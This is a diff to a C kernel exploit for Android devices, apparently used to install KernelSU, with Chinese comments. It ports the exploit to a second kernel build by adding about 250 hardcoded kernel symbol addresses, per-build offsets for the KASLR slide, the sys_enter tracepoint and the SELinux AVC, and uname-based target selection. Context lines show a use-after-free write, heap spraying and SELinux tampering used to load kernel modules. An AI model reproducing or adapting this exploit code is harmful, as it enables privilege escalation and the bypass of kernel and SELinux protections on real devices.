@@ -29,6 +29,7 @@
 #include <sys/socket.h>
 #include <sys/stat.h>
 #include <sys/syscall.h>
+#include <sys/utsname.h>
 #include <elf.h>
 #include <linux/uhid.h>
 
@@ -65,20 +66,26 @@
 /* AVC 段的写失手重试轮数 */
 #define AVC_ATTEMPTS 3
 
-/* 运行时以 argv 为准，宏只当默认值 */
-static const char *ksu_module_path = KSU_MODULE_PATH;
-static const char *ksufd_module_path = KSUFD_MODULE_PATH;
+/* 运行时以 argv 为准，环境变量次之，宏只当默认值。App 域 staging 由引擎把
+ * 模块落在 filesDir 并经 XRING_KSU_KO / XRING_KSUFD_KO 传入。 */
+static const char *xring_path(const char *env_name, const char *fallback)
+{
+    const char *e = getenv(env_name);
+    return (e != NULL && e[0] != '\0') ? e : fallback;
+}
+static const char *ksu_module_path;
+static const char *ksufd_module_path;
 
 /*
  * sys_enter handler 命中后把 syscallno 改成空槽，再靠 sys_call_table 上的
  * dispatcher 接管。那张表在 .rodata，本机写不进去，所以要么清 funcs 让
  * __DO_TRACE 整段跳过，要么用 ksufd 的影子表替掉 table 指针。
  */
-#define LINK_TRACEPOINT_SYS_ENTER UINT64_C(0xffffffc082866c38)
 #define LINK_TRACEPOINT_FUNCS_OFF UINT64_C(0x38)
-/* ksys_write+0x0 之后那条 lr 的相对位置，用来反推 KASLR slide */
-#define LINK_KSYS_WRITE_LR UINT64_C(0xffffffc080176ad4)
-#define LINK_SELINUX_AVC UINT64_C(0xffffffc082957e10)
+/* v2 (abogki553682993) 默认值；select_kernel_links() 按内核 build 覆盖成 v3。 */
+static unsigned long long link_tracepoint_sys_enter = 0xffffffc082866c38ULL;
+static unsigned long long link_ksys_write_lr        = 0xffffffc080176ad4ULL;
+static unsigned long long link_selinux_avc          = 0xffffffc082957e10ULL;
 /* finit_module 的 flags：0 正常，2 = MODULE_INIT_IGNORE_VERMAGIC */
 static int ksu_finit_flags;
 
@@ -263,7 +270,7 @@ static unsigned long long read_slide(void)
     if (!lr)
         return 0;
     /* 无符号减法自动回绕，不需要额外掩码 */
-    return lr - LINK_KSYS_WRITE_LR;
+    return lr - link_ksys_write_lr;
 }
 
 /*
@@ -912,6 +919,275 @@ static const struct ksu_symbol ksu_symbols_v2[] = {
     {"security_validate_transition", UINT64_C(0xffffffc080437438)},
 };
 
+/* lhasa / Xring O3 build abogki587179908（OS4.0.100.1 起），与 v2 同序同长。 */
+static const struct ksu_symbol ksu_symbols_v3[] = {
+    {"___ratelimit", UINT64_C(0xffffffc0801cc97c)},
+    {"__alloc_pages_noprof", UINT64_C(0xffffffc0801ad460)},
+    {"__arch_copy_from_user", UINT64_C(0xffffffc080221e40)},
+    {"__arch_copy_to_user", UINT64_C(0xffffffc08022f4c0)},
+    {"__arm64_sys_close", UINT64_C(0xffffffc080791578)},
+    {"__arm64_sys_setns", UINT64_C(0xffffffc08055e41c)},
+    {"__check_object_size", UINT64_C(0xffffffc0801150a4)},
+    {"__copy_overflow", UINT64_C(0xffffffc080271ed8)},
+    {"__cpu_online_mask", UINT64_C(0xffffffc0826bbf28)},
+    {"__fortify_panic", UINT64_C(0xffffffc08004c348)},
+    {"__free_pages", UINT64_C(0xffffffc0801c6320)},
+    {"__hashtab_insert", UINT64_C(0xffffffc080936f80)},
+    {"__init_waitqueue_head", UINT64_C(0xffffffc0801ab1ec)},
+    {"__kmalloc_cache_noprof", UINT64_C(0xffffffc0801a8980)},
+    {"__kmalloc_noprof", UINT64_C(0xffffffc0801a91f0)},
+    {"__kvmalloc_node_noprof", UINT64_C(0xffffffc0801a96b8)},
+    {"__list_add_valid_or_report", UINT64_C(0xffffffc08004f7e8)},
+    {"__list_del_entry_valid_or_report", UINT64_C(0xffffffc080113718)},
+    {"__mutex_init", UINT64_C(0xffffffc0801ab860)},
+    {"__num_online_cpus", UINT64_C(0xffffffc0826bbf50)},
+    {"__put_cred", UINT64_C(0xffffffc08026f7fc)},
+    {"__put_task_struct_rcu_cb", UINT64_C(0xffffffc08029c524)},
+    {"__rcu_read_lock", UINT64_C(0xffffffc080111aec)},
+    {"__rcu_read_unlock", UINT64_C(0xffffffc080111b08)},
+    {"__set_fixmap", UINT64_C(0xffffffc08037e738)},
+    {"__stack_chk_fail", UINT64_C(0xffffffc08130fecc)},
+    {"__task_pid_nr_ns", UINT64_C(0xffffffc08015fd9c)},
+    {"__tracepoint_sys_enter", UINT64_C(0xffffffc082876838)},
+    {"__wake_up", UINT64_C(0xffffffc0801687fc)},
+    {"__warn_printk", UINT64_C(0xffffffc08004e93c)},
+    {"_copy_to_iter", UINT64_C(0xffffffc080144de4)},
+    {"_find_first_bit", UINT64_C(0xffffffc08011ae58)},
+    {"_find_next_bit", UINT64_C(0xffffffc08011b518)},
+    {"_printk", UINT64_C(0xffffffc080177324)},
+    {"_raw_read_lock", UINT64_C(0xffffffc0813204b4)},
+    {"_raw_read_unlock", UINT64_C(0xffffffc081320658)},
+    {"_raw_spin_lock", UINT64_C(0xffffffc0813200c8)},
+    {"_raw_spin_lock_irq", UINT64_C(0xffffffc0813201d0)},
+    {"_raw_spin_lock_irqsave", UINT64_C(0xffffffc081320134)},
+    {"_raw_spin_unlock", UINT64_C(0xffffffc0813202bc)},
+    {"_raw_spin_unlock_irq", UINT64_C(0xffffffc081320364)},
+    {"_raw_spin_unlock_irqrestore", UINT64_C(0xffffffc081320308)},
+    {"_raw_write_lock_irq", UINT64_C(0xffffffc081320968)},
+    {"_raw_write_unlock_irq", UINT64_C(0xffffffc081320ac0)},
+    {"abort_creds", UINT64_C(0xffffffc0800aec54)},
+    {"alloc_uid", UINT64_C(0xffffffc08047811c)},
+    {"alt_cb_patch_nops", UINT64_C(0xffffffc08131349c)},
+    {"anon_inode_create_getfile", UINT64_C(0xffffffc0800a5908)},
+    {"anon_inode_getfile", UINT64_C(0xffffffc0801ab374)},
+    {"arm64_use_ng_mappings", UINT64_C(0xffffffc0826bbe0c)},
+    {"avc_has_perm", UINT64_C(0xffffffc080199ed8)},
+    {"avc_ss_reset", UINT64_C(0xffffffc08092d6dc)},
+    {"avtab_alloc", UINT64_C(0xffffffc080938110)},
+    {"avtab_destroy", UINT64_C(0xffffffc080938040)},
+    {"avtab_insert_nonunique", UINT64_C(0xffffffc080937d60)},
+    {"avtab_search_node", UINT64_C(0xffffffc08011b2e4)},
+    {"avtab_search_node_next", UINT64_C(0xffffffc08011ad30)},
+    {"bcmp", UINT64_C(0xffffffc08019cc04)},
+    {"bin2hex", UINT64_C(0xffffffc080a1bf5c)},
+    {"caches_clean_inval_pou", UINT64_C(0xffffffc0802aba20)},
+    {"call_rcu", UINT64_C(0xffffffc0801136f0)},
+    {"change_pid", UINT64_C(0xffffffc0800c5490)},
+    {"commit_creds", UINT64_C(0xffffffc0802beed8)},
+    {"cond_compute_av", UINT64_C(0xffffffc08011b27c)},
+    {"copy_from_user_nofault", UINT64_C(0xffffffc080451500)},
+    {"copy_to_kernel_nofault", UINT64_C(0xffffffc080470bd8)},
+    {"copy_to_user_nofault", UINT64_C(0xffffffc08071ecdc)},
+    {"crypto_alloc_shash", UINT64_C(0xffffffc08007deb4)},
+    {"crypto_destroy_tfm", UINT64_C(0xffffffc0800ea410)},
+    {"crypto_shash_digest", UINT64_C(0xffffffc0800ea618)},
+    {"current_is_single_threaded", UINT64_C(0xffffffc08005f790)},
+    {"d_path", UINT64_C(0xffffffc080132c20)},
+    {"dcache_clean_inval_poc", UINT64_C(0xffffffc0802abbd4)},
+    {"dentry_open", UINT64_C(0xffffffc08043134c)},
+    {"dentry_open_nonotify", UINT64_C(0xffffffc080790af4)},
+    {"down_read", UINT64_C(0xffffffc081317748)},
+    {"down_write", UINT64_C(0xffffffc081317da0)},
+    {"ebitmap_contains", UINT64_C(0xffffffc08019bccc)},
+    {"ebitmap_destroy", UINT64_C(0xffffffc0801a3888)},
+    {"ebitmap_equal", UINT64_C(0xffffffc08019ceec)},
+    {"ebitmap_get_bit", UINT64_C(0xffffffc08019bc64)},
+    {"ebitmap_set_bit", UINT64_C(0xffffffc080225120)},
+    {"ext4_unregister_sysfs", UINT64_C(0xffffffc08084f1f0)},
+    {"fd_install", UINT64_C(0xffffffc080126638)},
+    {"fget", UINT64_C(0xffffffc080169a08)},
+    {"filp_close", UINT64_C(0xffffffc0802a020c)},
+    {"filp_open", UINT64_C(0xffffffc080790d68)},
+    {"find_pid_ns", UINT64_C(0xffffffc0800cfc58)},
+    {"find_task_by_vpid", UINT64_C(0xffffffc08013d7cc)},
+    {"find_vpid", UINT64_C(0xffffffc08023fffc)},
+    {"finish_wait", UINT64_C(0xffffffc080131244)},
+    {"fput", UINT64_C(0xffffffc0801693ac)},
+    {"free_pids", UINT64_C(0xffffffc0802d6f34)},
+    {"free_uid", UINT64_C(0xffffffc080286b2c)},
+    {"fsnotify_add_mark", UINT64_C(0xffffffc0807c78bc)},
+    {"fsnotify_alloc_group", UINT64_C(0xffffffc0802d5300)},
+    {"fsnotify_destroy_mark", UINT64_C(0xffffffc08045d150)},
+    {"fsnotify_init_mark", UINT64_C(0xffffffc0803c0fb0)},
+    {"fsnotify_put_group", UINT64_C(0xffffffc08042a118)},
+    {"fsnotify_put_mark", UINT64_C(0xffffffc08028505c)},
+    {"generic_file_llseek", UINT64_C(0xffffffc0802deac8)},
+    {"get_pid_task", UINT64_C(0xffffffc0801b0578)},
+    {"get_task_cred", UINT64_C(0xffffffc08004b388)},
+    {"get_unused_fd_flags", UINT64_C(0xffffffc08011ba74)},
+    {"groups_alloc", UINT64_C(0xffffffc080562310)},
+    {"groups_free", UINT64_C(0xffffffc080286454)},
+    {"groups_sort", UINT64_C(0xffffffc0805623e0)},
+    {"ihold", UINT64_C(0xffffffc0801ab414)},
+    {"init_mm", UINT64_C(0xffffffc082795c40)},
+    {"init_pid_ns", UINT64_C(0xffffffc0826e2270)},
+    {"init_task", UINT64_C(0xffffffc0826cf240)},
+    {"init_wait_entry", UINT64_C(0xffffffc08028ed00)},
+    {"iput", UINT64_C(0xffffffc0801fe46c)},
+    {"iterate_dir", UINT64_C(0xffffffc080365ca0)},
+    {"kallsyms_lookup", UINT64_C(0xffffffc0805f4884)},
+    {"kallsyms_lookup_name", UINT64_C(0xffffffc0805f4260)},
+    {"kallsyms_lookup_size_offset", UINT64_C(0xffffffc0805f4778)},
+    {"kallsyms_on_each_symbol", UINT64_C(0xffffffc0805f4554)},
+    {"kasan_flag_enabled", UINT64_C(0xffffffc082956438)},
+    {"kasprintf", UINT64_C(0xffffffc08008caf4)},
+    {"kern_path", UINT64_C(0xffffffc080376a24)},
+    {"kernel_read", UINT64_C(0xffffffc08037bfd4)},
+    {"kernel_write", UINT64_C(0xffffffc080791e84)},
+    {"kfree", UINT64_C(0xffffffc080119a4c)},
+    {"kick_all_cpus_sync", UINT64_C(0xffffffc08037e704)},
+    {"kmalloc_caches", UINT64_C(0xffffffc081a27418)},
+    {"kmemdup_noprof", UINT64_C(0xffffffc0802d96e4)},
+    {"kmemdup_nul", UINT64_C(0xffffffc0802d1d2c)},
+    {"kobject_del", UINT64_C(0xffffffc0813030bc)},
+    {"krealloc_node_align_noprof", UINT64_C(0xffffffc08040d8e0)},
+    {"kstrdup", UINT64_C(0xffffffc0802d15c8)},
+    {"kstrtouint", UINT64_C(0xffffffc080273788)},
+    {"kstrtoull", UINT64_C(0xffffffc080273808)},
+    {"ksys_unshare", UINT64_C(0xffffffc0804400a8)},
+    {"ktime_get", UINT64_C(0xffffffc08014f090)},
+    {"kvfree", UINT64_C(0xffffffc08015b688)},
+    {"kvfree_call_rcu", UINT64_C(0xffffffc08015b258)},
+    {"kvrealloc_node_align_noprof", UINT64_C(0xffffffc0807563e4)},
+    {"mem_alloc_profiling_key", UINT64_C(0xffffffc082970d00)},
+    {"memchr", UINT64_C(0xffffffc0802204a4)},
+    {"memcpy", UINT64_C(0xffffffc0812fa4ec)},
+    {"memset", UINT64_C(0xffffffc080483808)},
+    {"memstart_addr", UINT64_C(0xffffffc081a1fcf0)},
+    {"mls_compute_context_len", UINT64_C(0xffffffc08047d054)},
+    {"mls_context_to_sid", UINT64_C(0xffffffc080224f08)},
+    {"mls_sid_to_context", UINT64_C(0xffffffc08047cd98)},
+    {"mntns_operations", UINT64_C(0xffffffc0813b65f0)},
+    {"module_put", UINT64_C(0xffffffc0801667e8)},
+    {"mutex_lock", UINT64_C(0xffffffc08131a98c)},
+    {"mutex_lock_interruptible", UINT64_C(0xffffffc08131afe4)},
+    {"mutex_unlock", UINT64_C(0xffffffc08131aa70)},
+    {"noop_llseek", UINT64_C(0xffffffc080791954)},
+    {"ns_get_path", UINT64_C(0xffffffc0807bbfcc)},
+    {"param_ops_bool", UINT64_C(0xffffffc081385f28)},
+    {"path_get", UINT64_C(0xffffffc0801ab29c)},
+    {"path_mount", UINT64_C(0xffffffc080373af0)},
+    {"path_put", UINT64_C(0xffffffc0801b5270)},
+    {"path_umount", UINT64_C(0xffffffc0807a5788)},
+    {"policydb_context_isvalid", UINT64_C(0xffffffc08025805c)},
+    {"policydb_destroy", UINT64_C(0xffffffc080938cac)},
+    {"policydb_filenametr_search", UINT64_C(0xffffffc08044c780)},
+    {"policydb_load_isids", UINT64_C(0xffffffc080939180)},
+    {"policydb_read", UINT64_C(0xffffffc0809394dc)},
+    {"policydb_write", UINT64_C(0xffffffc08093b290)},
+    {"prepare_creds", UINT64_C(0xffffffc08026daa0)},
+    {"prepare_to_wait_event", UINT64_C(0xffffffc08013aab4)},
+    {"put_unused_fd", UINT64_C(0xffffffc08029adf8)},
+    {"queue_work_on", UINT64_C(0xffffffc08019db48)},
+    {"refcount_warn_saturate", UINT64_C(0xffffffc08011a470)},
+    {"register_kprobe", UINT64_C(0xffffffc0806166b4)},
+    {"register_kretprobe", UINT64_C(0xffffffc08061775c)},
+    {"schedule", UINT64_C(0xffffffc08131651c)},
+    {"scnprintf", UINT64_C(0xffffffc0802d0640)},
+    {"seccomp_filter_release", UINT64_C(0xffffffc0802a0f40)},
+    {"security_bounded_transition", UINT64_C(0xffffffc08093e94c)},
+    {"security_release_secctx", UINT64_C(0xffffffc08005805c)},
+    {"security_secctx_to_secid", UINT64_C(0xffffffc080928c14)},
+    {"security_secid_to_secctx", UINT64_C(0xffffffc080290590)},
+    {"selinux_blob_sizes", UINT64_C(0xffffffc081a31af8)},
+    {"selinux_setprocattr", UINT64_C(0xffffffc0802e9db4)},
+    {"selinux_state", UINT64_C(0xffffffc082969630)},
+    {"selinux_status_update_policyload", UINT64_C(0xffffffc08093671c)},
+    {"selnl_notify_policyload", UINT64_C(0xffffffc080935f14)},
+    {"set_cred_ucounts", UINT64_C(0xffffffc0802d3d4c)},
+    {"set_fs_pwd", UINT64_C(0xffffffc08041a36c)},
+    {"set_groups", UINT64_C(0xffffffc0800a5038)},
+    {"sidtab_context_to_sid", UINT64_C(0xffffffc0802596bc)},
+    {"sidtab_destroy", UINT64_C(0xffffffc080937bd0)},
+    {"sidtab_search_entry", UINT64_C(0xffffffc08019b684)},
+    {"sidtab_sid2str_get", UINT64_C(0xffffffc0802d9570)},
+    {"sidtab_sid2str_put", UINT64_C(0xffffffc0802d9748)},
+    {"sized_strscpy", UINT64_C(0xffffffc080148124)},
+    {"snprintf", UINT64_C(0xffffffc080110fbc)},
+    {"sprintf", UINT64_C(0xffffffc080110004)},
+    {"sscanf", UINT64_C(0xffffffc080272d74)},
+    {"static_key_count", UINT64_C(0xffffffc0801c6308)},
+    {"static_key_disable", UINT64_C(0xffffffc080715d58)},
+    {"static_key_enable", UINT64_C(0xffffffc08005e46c)},
+    {"stop_machine", UINT64_C(0xffffffc080607ca4)},
+    {"strchr", UINT64_C(0xffffffc080225938)},
+    {"strchrnul", UINT64_C(0xffffffc080460eac)},
+    {"strcmp", UINT64_C(0xffffffc080221a10)},
+    {"strlen", UINT64_C(0xffffffc080225a90)},
+    {"strncmp", UINT64_C(0xffffffc080226980)},
+    {"strncpy_from_user", UINT64_C(0xffffffc0801aa68c)},
+    {"strncpy_from_user_nofault", UINT64_C(0xffffffc08071ee0c)},
+    {"strnlen", UINT64_C(0xffffffc08022f928)},
+    {"strrchr", UINT64_C(0xffffffc0803d3e80)},
+    {"strsep", UINT64_C(0xffffffc080303650)},
+    {"strstr", UINT64_C(0xffffffc080134b18)},
+    {"symtab_insert", UINT64_C(0xffffffc0809373c4)},
+    {"symtab_search", UINT64_C(0xffffffc0801280c0)},
+    {"synchronize_rcu", UINT64_C(0xffffffc0802c5a00)},
+    {"synchronize_rcu_tasks_trace", UINT64_C(0xffffffc0805be558)},
+    {"system_percpu_wq", UINT64_C(0xffffffc081a27150)},
+    {"task_work_add", UINT64_C(0xffffffc0802a04d4)},
+    {"tasklist_lock", UINT64_C(0xffffffc0826b7040)},
+    {"tracepoint_probe_register_prio", UINT64_C(0xffffffc08061d254)},
+    {"tracepoint_probe_unregister", UINT64_C(0xffffffc08061d3a8)},
+    {"try_module_get", UINT64_C(0xffffffc080166588)},
+    {"unregister_kprobe", UINT64_C(0xffffffc080616fe4)},
+    {"unregister_kretprobe", UINT64_C(0xffffffc080617c50)},
+    {"up_read", UINT64_C(0xffffffc080115540)},
+    {"up_write", UINT64_C(0xffffffc080120268)},
+    {"validate_usercopy_range", UINT64_C(0xffffffc081a275c8)},
+    {"vmalloc_noprof", UINT64_C(0xffffffc0803c4860)},
+    {"param_ops_charp", UINT64_C(0xffffffc081385f08)},
+    {"down_read_trylock", UINT64_C(0xffffffc08013a7cc)},
+    {"get_free_pages_noprof", UINT64_C(0xffffffc0802685f0)},
+    {"dentry_path_raw", UINT64_C(0xffffffc080225420)},
+    {"free_pages", UINT64_C(0xffffffc080289020)},
+    {"__arm64_sys_unshare", UINT64_C(0xffffffc080541f0c)},
+    {"sort", UINT64_C(0xffffffc080320278)},
+    {"bsearch", UINT64_C(0xffffffc0801e6388)},
+    {"_raw_write_lock", UINT64_C(0xffffffc081320830)},
+    {"_raw_write_unlock", UINT64_C(0xffffffc081320a54)},
+    {"_ctype", UINT64_C(0xffffffc0815aea2c)},
+    {"strncasecmp", UINT64_C(0xffffffc080225f5c)},
+    {"__cpu_possible_mask", UINT64_C(0xffffffc081a27130)},
+    {"__sw_hweight64", UINT64_C(0xffffffc080153dc8)},
+    {"__per_cpu_offset", UINT64_C(0xffffffc0826bc360)},
+    {"vzalloc_noprof", UINT64_C(0xffffffc0803c4998)},
+    {"vfree", UINT64_C(0xffffffc0802885c4)},
+    {"strndup_user", UINT64_C(0xffffffc08011ddc0)},
+    {"uts_sem", UINT64_C(0xffffffc0826e18b8)},
+    {"init_uts_ns", UINT64_C(0xffffffc082866290)},
+    {"shmem_file_setup", UINT64_C(0xffffffc0803add10)},
+    {"ktime_get_with_offset", UINT64_C(0xffffffc0801d30d8)},
+    {"ns_to_timespec64", UINT64_C(0xffffffc0801e9d68)},
+    {"audit_log_end", UINT64_C(0xffffffc0802e8078)},
+    {"audit_log_format", UINT64_C(0xffffffc0802e8c1c)},
+    {"audit_log_n_untrustedstring", UINT64_C(0xffffffc080608444)},
+    {"audit_log_start", UINT64_C(0xffffffc0802e75cc)},
+    {"bpf_get_btf_vmlinux", UINT64_C(0xffffffc080683f1c)},
+    {"btf_find_by_name_kind", UINT64_C(0xffffffc0806cfa40)},
+    {"btf_name_by_offset", UINT64_C(0xffffffc0806cfb6c)},
+    {"btf_type_by_id", UINT64_C(0xffffffc08040a898)},
+    {"btf_type_skip_modifiers", UINT64_C(0xffffffc0806d002c)},
+    {"cap_capable", UINT64_C(0xffffffc0801ef0b8)},
+    {"copy_from_kernel_nofault", UINT64_C(0xffffffc080132fdc)},
+    {"init_user_ns", UINT64_C(0xffffffc0826e10d8)},
+    {"inode_owner_or_capable", UINT64_C(0xffffffc08026e674)},
+    {"security_validate_transition", UINT64_C(0xffffffc0802cfad0)},
+};
+
+static const struct ksu_symbol *ksu_symbols = ksu_symbols_v2;
+
 #define KSU_SYMBOL_COUNT (sizeof(ksu_symbols_v2) / sizeof(ksu_symbols_v2[0]))
 
 
@@ -924,8 +1200,8 @@ static const struct ksu_symbol *ksu_symbol_find(const char *name)
      * 查不到，而两百多条的 strcmp 开销可以忽略。
      */
     for (i = 0; i < KSU_SYMBOL_COUNT; i++)
-        if (!strcmp(name, ksu_symbols_v2[i].name))
-            return &ksu_symbols_v2[i];
+        if (!strcmp(name, ksu_symbols[i].name))
+            return &ksu_symbols[i];
     return NULL;
 }
 
@@ -1173,8 +1449,8 @@ static int load_ksufd_module(unsigned int target_uid)
     int result;
     int index;
 
-    if (ksu_read_file(KSUFD_MODULE_PATH, &image, &size)) {
-        printf("KSUFD_LOAD_FAIL stage=read path=%s errno=%d\n", KSUFD_MODULE_PATH, errno);
+    if (ksu_read_file(ksufd_module_path, &image, &size)) {
+        printf("KSUFD_LOAD_FAIL stage=read path=%s errno=%d\n", ksufd_module_path, errno);
         return -1;
     }
     if (ksu_patch_module(image, size, &patched, &missing) || missing) {
@@ -1395,7 +1671,7 @@ out:
  */
 static void defuse_sys_enter(unsigned char *buf, long spray_n, long spread_ms)
 {
-    unsigned long long addr = LINK_TRACEPOINT_SYS_ENTER + kernel_slide +
+    unsigned long long addr = link_tracepoint_sys_enter + kernel_slide +
                               LINK_TRACEPOINT_FUNCS_OFF;
 
     printf("[*] 清 __tracepoint_sys_enter->funcs: 0x%llx\n", addr);
@@ -1403,6 +1679,30 @@ static void defuse_sys_enter(unsigned char *buf, long spray_n, long spread_ms)
         fprintf(stderr, "[-] 清 funcs 的 UAF 写失败\n");
     spray_drain();
     usleep(200 * 1000);
+}
+
+/*
+ * 按内核 build 选链接表与符号表：abogki553682993 用 v2（默认值），
+ * abogki587179908（lhasa / Xring O3，OS4.0.100.1 起）用 v3。都不符返回 0。
+ */
+static int select_kernel_links(void)
+{
+    struct utsname u;
+
+    if (uname(&u) != 0)
+        return 0;
+    if (strstr(u.release, "-abogki587179908-4k")) {
+        link_tracepoint_sys_enter = 0xffffffc082876838ULL;
+        link_ksys_write_lr        = 0xffffffc0801620b8ULL;
+        link_selinux_avc          = 0xffffffc082967e10ULL;
+        ksu_symbols = ksu_symbols_v3;
+        return 1;
+    }
+    if (strstr(u.release, "-abogki553682993-4k")) {
+        ksu_symbols = ksu_symbols_v2;   /* 链接表默认值已是 v2 */
+        return 1;
+    }
+    return 0;
 }
 
 int main(int argc, char **argv)
@@ -1421,6 +1721,9 @@ int main(int argc, char **argv)
     if (!buf)
         return 1;
 
+    ksu_module_path = xring_path("XRING_KSU_KO", KSU_MODULE_PATH);
+    ksufd_module_path = xring_path("XRING_KSUFD_KO", KSUFD_MODULE_PATH);
+
     phase("START");
     printf("[*] uid=%d euid=%d\n", getuid(), geteuid());
 
@@ -1432,6 +1735,16 @@ int main(int argc, char **argv)
          * 只能靠 kprobe 读 ksys_write 的 lr 反推 slide。
          */
         app_mode = 1;
+        if (!select_kernel_links()) {
+            struct utsname u;
+            uname(&u);
+            fprintf(stderr, "[-] 内核不符：release=%s（需 *abogki553682993/587179908-4k）\n",
+                    u.release);
+            printf("KSU_STATE FAIL\n");
+            fflush(stdout);
+            free(buf);
+            return 32;
+        }
         printf("[*] %s：取 KASLR slide\n", KSU_DISPLAY_NAME);
         fflush(stdout);
 
@@ -1451,7 +1764,7 @@ int main(int argc, char **argv)
             return 1;
         }
         kernel_slide = slide;
-        avc_base = LINK_SELINUX_AVC + slide;
+        avc_base = link_selinux_avc + slide;
         printf("[+] slide=0x%llx\n", slide);
         printf("[*] selinux_avc=0x%llx\n", (unsigned long long)avc_base);
 
